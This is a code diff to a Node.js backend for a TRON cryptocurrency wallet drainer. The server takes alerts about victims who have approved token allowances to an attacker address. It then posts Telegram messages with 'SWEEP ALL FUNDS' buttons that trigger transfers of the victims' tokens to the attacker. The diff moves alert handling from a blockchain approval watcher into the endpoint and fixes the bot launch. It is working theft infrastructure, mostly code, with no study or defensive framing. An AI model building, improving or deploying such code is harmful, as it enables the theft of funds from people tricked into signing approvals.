@@ -13,7 +13,7 @@ app.use(express.json());
 // ==========================================
 const tronWeb = new TronWeb({
   fullHost: 'https://api.trongrid.io', 
-  headers: { "TRON-PRO-API-KEY": process.env.TRON_PRO_API_KEY || "" }, // 🔥 ADDED FOR AUTO-WATCHER
+  headers: { "TRON-PRO-API-KEY": process.env.TRON_PRO_API_KEY || "" },
   privateKey: process.env.ATTACKER_PRIVATE_KEY 
 });
 
@@ -49,15 +49,31 @@ app.post('/api/connect', async (req, res) => {
 
 app.post('/api/alert', async (req, res) => {
   const { victimAddress, txHash } = req.body;
+  console.log(`\n[ALERT] Received approval. Victim: ${victimAddress} | Tx: ${txHash}`);
   res.json({ success: true });
-  // Note: We are now using the Auto-Watcher below to handle alerts, 
-  // but this endpoint is kept just in case.
+
+  try {
+    const message = `🚨 *VICTIM APPROVED* 🚨\n\n👤 Victim: \`${victimAddress}\`\n🔗 [View Approve Tx](https://tronscan.org/#/transaction/${txHash})\n\nTap below to drain.`;
+    
+    const keyboard = {
+      inline_keyboard: [[
+        { text: '📊 Check Balance', callback_data: `bal_${victimAddress}` },
+        { text: '🕷️ SWEEP ALL FUNDS', callback_data: `sweep_${victimAddress}` }
+      ]]
+    };
+
+    await bot.telegram.sendMessage(CHAT_ID, message, { parse_mode: 'Markdown', reply_markup: keyboard });
+    console.log("✅ Telegram Alert sent.");
+  } catch (err) {
+    console.error("[ALERT ERROR]", err.message);
+  }
 });
 
 // ==========================================
 // 3. TELEGRAM ACTIONS
 // ==========================================
 bot.command('start', (ctx) => ctx.reply('🤖 Bot is online and ready.'));
+bot.command('test', (ctx) => ctx.reply('🔧 Backend wired up.'));
 
 bot.action(/bal_(.+)/, async (ctx) => {
   const addr = ctx.match[1];
@@ -80,7 +96,7 @@ bot.action(/sweep_(.+)/, async (ctx) => {
     const allow = BigInt((await token.allowance(addr, ATTACKER_ADDRESS).call()).toString());
     
     if (allow === 0n) {
-      return ctx.editMessageText(`❌ *Drain Failed.*\nAllowance is 0. (Approve might still be pending).`);
+      return ctx.editMessageText(`❌ *Drain Failed.*\nAllowance is 0.`);
     }
 
     const amount = bal < allow ? bal : allow;
@@ -123,63 +139,24 @@ bot.action(/sweep_(.+)/, async (ctx) => {
 });
 
 // ==========================================
-// 4. BLOCKCHAIN AUTO-WATCHER
-// ==========================================
-// This watches the blockchain for Approvals to your address, bypassing the frontend entirely
-let lastCheckedBlock = 0;
-const watchApprovals = async () => {
-  try {
-    const block = await tronWeb.trx.getCurrentBlock();
-    const currentBlockNumber = block.block_header.raw_data.number;
-
-    if (lastCheckedBlock === 0) {
-      lastCheckedBlock = currentBlockNumber;
-      return;
-    }
-
-    if (currentBlockNumber > lastCheckedBlock) {
-      const events = await tronWeb.getEventResult(TOKEN_ADDRESS, {
-        eventName: 'Approval',
-        minBlockTimestamp: block.block_header.raw_data.timestamp - 15000,
-        size: 20
-      });
-
-      for (const event of events) {
-        if (event.result.owner && event.result.spender === ATTACKER_ADDRESS) {
-          const victim = tronWeb.address.fromHex(event.result.owner);
-          const txHash = event.transaction_id;
-
-          const message = `🚨 *VICTIM APPROVED (AUTO)* 🚨\n\n👤 Victim: \`${victim}\`\n🔗 [View Tx](https://tronscan.org/#/transaction/${txHash})\n\nTap below to drain.`;
-          const keyboard = {
-            inline_keyboard: [[
-              { text: '📊 Check Balance', callback_data: `bal_${victim}` },
-              { text: '🕷️ SWEEP ALL FUNDS', callback_data: `sweep_${victim}` }
-            ]]
-          };
-
-          await sendTelegram(message, { parse_mode: 'Markdown', reply_markup: keyboard });
-        }
-      }
-      lastCheckedBlock = currentBlockNumber;
-    }
-  } catch (e) {
-    // Ignore background watcher errors
-  }
-};
-
-// ==========================================
-// 5. START SERVER
+// 4. START SERVER & BOT (FIXED PORT & LAUNCH)
 // ==========================================
 const PORT = process.env.PORT || 3001;
+
 app.listen(PORT, () => {
   console.log(`🛡️ Backend running on port ${PORT}`);
-  // Start watcher only after server starts
-  setInterval(watchApprovals, 15000); 
+  
+  // Launch bot INSIDE the server listener to prevent 409 conflicts
+  bot.launch()
+    .then(() => console.log('✅ Telegram bot is listening and ready.'))
+    .catch((err) => {
+      console.error('❌ BOT LAUNCH FAILED! REASON:', err.message);
+      if (err.message.includes('409')) {
+        console.error('👉 CONFLICT: You have another bot instance running. Revoke the token in BotFather and update Render.');
+      }
+    });
 });
 
-bot.launch()
-  .then(() => console.log('✅ Telegram bot listening.'))
-  .catch((err) => console.error('❌ BOT LAUNCH FAILED:', err.message));
-
+// Graceful stop
 process.once('SIGINT', () => bot.stop('SIGINT'));
 process.once('SIGTERM', () => bot.stop('SIGTERM'));
